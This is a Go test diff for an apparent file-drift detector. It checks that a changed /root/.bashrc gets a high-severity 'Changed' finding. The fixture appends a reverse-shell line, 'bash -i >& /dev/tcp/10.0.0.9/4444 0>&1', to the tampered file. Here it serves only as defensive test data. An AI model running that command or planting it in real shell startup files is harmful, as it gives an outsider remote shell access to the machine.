@@ -394,3 +394,21 @@ func TestSeenInLatest(t *testing.T) {
 		t.Error("removed key still seen")
 	}
 }
+
+func TestChangedFileIsDrift(t *testing.T) {
+	st := openStore(t)
+	f := cleanFacts()
+	f.Files = []collect.WatchedFile{{Path: "/root/.bashrc", SHA256: strings.Repeat("a", 64), Lines: []string{"alias ll='ls -l'"}}}
+	run(t, st, f)
+	if _, err := AcceptLatest(context.Background(), st, "web"); err != nil {
+		t.Fatal(err)
+	}
+	f.Files[0].SHA256 = strings.Repeat("b", 64)
+	f.Files[0].Lines = append(f.Files[0].Lines, "bash -i >& /dev/tcp/10.0.0.9/4444 0>&1")
+	res := run(t, st, f)
+	got := ids(res.Findings)
+	s4, ok := got["S4"]
+	if !ok || s4.Severity != checks.High || !strings.HasPrefix(s4.Title, "Changed") {
+		t.Errorf("findings = %+v", res.Findings)
+	}
+}
